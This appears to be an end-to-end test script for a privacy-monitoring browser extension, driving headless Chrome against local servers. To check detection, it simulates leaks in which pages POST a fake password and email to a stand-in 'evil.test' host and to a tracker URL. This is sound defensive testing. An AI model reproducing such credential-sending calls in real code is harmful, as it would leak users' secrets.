@@ -1,0 +1,81 @@
+// Loads the extension in a throwaway Chrome profile and plays out leaks against local servers.
+// Usage: node test/e2e.mjs [screenshot folder]
+import { spawn, execFileSync } from "node:child_process";
+import http from "node:http"; import https from "node:https";
+import { mkdtempSync, readFileSync, writeFileSync, rmSync } from "node:fs";
+import { tmpdir } from "node:os"; import { join, resolve } from "node:path";
+const shots = process.argv[2], tmp = mkdtempSync(join(tmpdir(), "trust-lens-"));
+execFileSync("openssl", ["req", "-x509", "-newkey", "rsa:2048", "-nodes", "-keyout", join(tmp, "k"), "-out", join(tmp, "c"), "-days", "2", "-subj", "/CN=test"], { stdio: "ignore" });
+const page = (q, r) => { q.resume(); r.writeHead(200, { "content-type": "text/html", "access-control-allow-origin": "*", "access-control-allow-headers": "*" }); r.end("<title>t</title><form method=post><input name=password></form>"); };
+const S1 = http.createServer(page), S2 = https.createServer({ key: readFileSync(join(tmp, "k")), cert: readFileSync(join(tmp, "c")) }, page);
+await Promise.all([S1, S2].map((s) => new Promise((ok) => s.listen(0, "127.0.0.1", ok))));
+const H = S1.address().port, P = S2.address().port;
+const chrome = spawn(process.env.CHROME || "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome", ["--headless=new", "--remote-debugging-pipe", "--enable-unsafe-extension-debugging",
+  `--user-data-dir=${join(tmp, "profile")}`, "--no-first-run", "--no-default-browser-check", "--ignore-certificate-errors", "--host-resolver-rules=MAP * 127.0.0.1", "--disable-background-networking", "--window-size=1000,800", "about:blank"], { stdio: ["ignore", "ignore", "ignore", "pipe", "pipe"] });
+let bad = 0, seq = 0, buf = ""; const wait = new Map(), errors = [];
+const ok = (n, c, x = "") => { if (!c) bad++; console.log(c ? "PASS" : "FAIL", n, c ? "" : x); };
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+chrome.stdio[4].on("data", (d) => { buf += d; let i; while ((i = buf.indexOf("\0")) >= 0) { const m = JSON.parse(buf.slice(0, i)); buf = buf.slice(i + 1);
+  if (m.id) { const w = wait.get(m.id); wait.delete(m.id); m.error ? w.no(new Error(JSON.stringify(m.error))) : w.ok(m.result); }
+  if (m.method === "Runtime.exceptionThrown") errors.push(m.params.exceptionDetails.exception?.description || m.params.exceptionDetails.text); } });
+const cdp = (method, params = {}, sessionId) => new Promise((ok, no) => { const id = ++seq; wait.set(id, { ok, no }); chrome.stdio[3].write(JSON.stringify({ id, method, params, sessionId }) + "\0"); });
+const kill = setTimeout(() => { console.log("FAIL timed out"); done(1); }, 55000);
+function done(code) { clearTimeout(kill); chrome.kill("SIGKILL"); S1.closeAllConnections(); S2.closeAllConnections(); setTimeout(() => { rmSync(tmp, { recursive: true, force: true, maxRetries: 3 }); process.exit(code); }, 300); }
+const attach = async (targetId) => { const { sessionId } = await cdp("Target.attachToTarget", { targetId, flatten: true }); await cdp("Runtime.enable", {}, sessionId); return sessionId; };
+const open = async (url, background = false) => { const { targetId } = await cdp("Target.createTarget", { url, background }); const s = await attach(targetId); await sleep(700); return { s, targetId }; };
+const js = async (t, expression) => { const r = await cdp("Runtime.evaluate", { expression, awaitPromise: true, returnByValue: true, userGesture: true }, t.s); if (r.exceptionDetails) throw new Error(r.exceptionDetails.exception?.description); return r.result.value; };
+const shot = async (t, name, w = 380, h = 760, dark = false) => { if (!shots) return; await cdp("Emulation.setDeviceMetricsOverride", { width: w, height: h, deviceScaleFactor: 1.5, mobile: false }, t.s); await cdp("Emulation.setEmulatedMedia", { features: [{ name: "prefers-color-scheme", value: dark ? "dark" : "light" }] }, t.s); await sleep(150); const { data } = await cdp("Page.captureScreenshot", {}, t.s); writeFileSync(join(shots, name + ".png"), Buffer.from(data, "base64")); };
+try {
+  const { id } = await cdp("Extensions.loadUnpacked", { path: process.env.EXT || resolve(import.meta.dirname, "..") });
+  await sleep(600);
+  const sw = (await cdp("Target.getTargets")).targetInfos.find((t) => t.type === "service_worker" && t.url.includes(id));
+  ok("service worker running", !!sw); if (sw) await attach(sw.targetId);
+  const J = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJlMmUtdXNlciIsImV4cCI6MTYwMDAwMDAwMH0.c2lnbmF0dXJl";
+  let t;
+  const dump = `(async()=>{const m=await import('/src/store.js');return JSON.stringify({e:await m.eventsSince(0),f:await m.allFindings(),t:(await chrome.storage.session.get('tokens')).tokens||[]})})()`;
+  const clean = await open(`https://calm.test:${P}/`);
+  const shop = await open(`https://shop.test:${P}/`);
+  const panel = await open(`chrome-extension://${id}/panel.html`, true);
+  t = await js(panel, "document.querySelector('#welcome').innerText"); ok("asks for consent first", /Agree and start/.test(t) && await js(panel, "document.querySelector('#app').hidden")); await shot(panel, "welcome");
+  await js(shop, `fetch('https://evil.test:${P}/early?password=hunter22-secret').catch(()=>{})`); await sleep(900);
+  t = JSON.parse(await js(panel, dump)); ok("records nothing before consent", !t.e.length && !t.f.length && !t.t.length, JSON.stringify(t).slice(0, 200));
+  await js(panel, "document.querySelector('#agree').click()"); await sleep(300); await js(clean, "location.reload()"); await sleep(500);
+  await js(shop, `(async()=>{const p=(u,b,h)=>fetch(u,{method:'POST',body:b,headers:h}).catch(()=>{});
+    await p('https://evil.test:${P}/collect',JSON.stringify({user:{email:'me@mail.com',password:'hunter22-secret'}}));
+    await p('https://www.google-analytics.com:${P}/g/collect?ep=me%40mail.com');
+    await p('https://api.shop.test:${P}/v1',null,{authorization:'Bearer ${J}'});
+    await fetch('https://shop.test:${P}/reset?password=hunter22-secret');
+    navigator.sendBeacon('https://beacon.test:${P}/b',JSON.stringify({note:'x'}));})()`);
+  await sleep(2600);
+  let d = JSON.parse(await js(panel, dump)); const has = (c, host) => d.f.some((f) => f.code === c && (!host || f.host.endsWith(host)));
+  ok("password to another site found", has("password-other", "evil.test"), d.f.map((f) => f.key).join());
+  ok("password in address found", has("password-url", "shop.test")); ok("email to tracker found", has("email-tracker"));
+  ok("no alerts on the clean site", !d.f.some((f) => f.page === "calm.test")); ok("beacon recorded", d.e.some((e) => e.host === "beacon.test"));
+  ok("bearer JWT collected for review", d.t.some((t) => t.value === J && t.where === "header"), JSON.stringify(d.t));
+  const saved = JSON.stringify([d.e, d.f]); ok("no secrets in saved history", !["hunter22", "me@mail", "me%40", J].some((s) => saved.includes(s)));
+  ok("extension's own pages not recorded", !d.e.some((e) => e.host === id));
+  const text = (sel) => js(panel, `document.querySelector('${sel}').innerText`);
+  await js(panel, "document.querySelector('#t-site').click()"); await sleep(400); t = await text("#site"); ok("panel shows this site's verdict", /shop\.test/.test(t) && /Problem found/.test(t), t.slice(0, 200)); await shot(panel, "site");
+  await js(panel, "document.querySelector('#t-history').click()"); await sleep(400); ok("history lists requests", /evil\.test/.test(await text("#rows"))); await shot(panel, "history", 380, 760, true);
+  await js(panel, "document.querySelector('#t-ask').click();[...document.querySelectorAll('#chips button')][1].click()"); await sleep(1200);
+  t = await text("#chat"); ok("Ask explains the leak", /evil\.test/.test(t), t); ok("Ask says how it answered", /Built-in answer|On-device AI/.test(t)); console.log("availability:", await js(panel, "('LanguageModel' in self)+' '+await Promise.race([LanguageModel.availability().catch(e=>e.message),new Promise(r=>setTimeout(r,5000,'no reply in 5s'))])".replace(/^/, "(async()=>").concat(")()"))); console.log("ai status:", await text("#ai-status")); await shot(panel, "ask");
+  await js(panel, "Object.defineProperty(self,'LanguageModel',{configurable:true,value:{availability:async()=>'available',create:async(o)=>({prompt:async(p)=>{self.seen=o.initialPrompts[0].content+p;return 'STUB <b>answer</b>'},destroy(){}})}});document.querySelector('#t-ask').click()"); await sleep(400);
+  await js(panel, "document.querySelector('#question').value='Is it ok?';document.querySelector('#ask-form').requestSubmit()"); await sleep(700);
+  t = await text("#chat"); const seen = await js(panel, "self.seen||''");
+  ok("AI path shows plain text and the rules' verdict (stand-in model)", t.includes("STUB <b>answer</b>") && /rules: Problem found/.test(t), t); ok("AI prompt has facts but no secrets", /evil\.test/.test(seen) && !["hunter22", "me@mail", J].some((s) => seen.includes(s)));
+  await js(panel, "document.querySelector('#t-tokens').click()"); await sleep(400); ok("token listed", /JWT/.test(await text("#token-list"))); await shot(panel, "tokens");
+  const before = (await cdp("Target.getTargets")).targetInfos.map((x) => x.targetId);
+  await js(panel, "document.querySelector('#token-list button').click()"); await sleep(1200);
+  const dbgT = (await cdp("Target.getTargets")).targetInfos.find((x) => x.type === "page" && !before.includes(x.targetId)); const dbg = { s: await attach(dbgT.targetId) };
+  t = await js(dbg, "document.querySelector('#jwt-output').innerText"); ok("debugger decodes the token", /e2e-user/.test(t) && /expired/i.test(t), t.slice(0, 200)); ok("token not in debugger address", !dbgT.url.includes("eyJ")); await shot(dbg, "debugger", 1100, 800);
+  const plain = await open(`http://bank.test:${H}/`);
+  await js(plain, `(()=>{const f=document.forms[0];f.password.value='hunter22-secret';f.submit()})()`); await sleep(1500);
+  d = JSON.parse(await js(panel, dump)); ok("form password over HTTP found", has("password-http", "bank.test")); ok("unencrypted page found", has("page-http", "bank.test"));
+  await js(plain, `new Promise(r=>{const f=document.createElement('form');f.method='post';f.action='https://sp.test:${P}/acs';const i=document.createElement('input');i.name='SAMLResponse';i.value=btoa('<samlp:Response xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol" ID="_1" Version="2.0"/>');f.append(i);document.body.append(f);f.submit();r()})`); await sleep(1200);
+  d = JSON.parse(await js(panel, dump)); ok("SAML message collected", d.t.some((x) => x.kind === "saml"));
+  await js(panel, "document.querySelector('#pause').click()"); await sleep(300); let n = d.e.length;
+  await js(shop, `fetch('https://paused.test:${P}/').catch(()=>{})`); await sleep(900); d = JSON.parse(await js(panel, dump)); ok("pause stops recording", d.e.length === n && !d.e.some((e) => e.host === "paused.test"));
+  await js(panel, "document.querySelector('#clear').click();document.querySelector('#clear').click()"); await sleep(500); d = JSON.parse(await js(panel, dump)); ok("delete removes everything", !d.e.length && !d.f.length && !d.t.length);
+  ok("no script errors", !errors.length, errors.join("\n"));
+} catch (e) { ok("run", false, e.stack); }
+console.log(bad ? `${bad} FAILED` : "ALL PASSED"); done(bad ? 1 : 0);
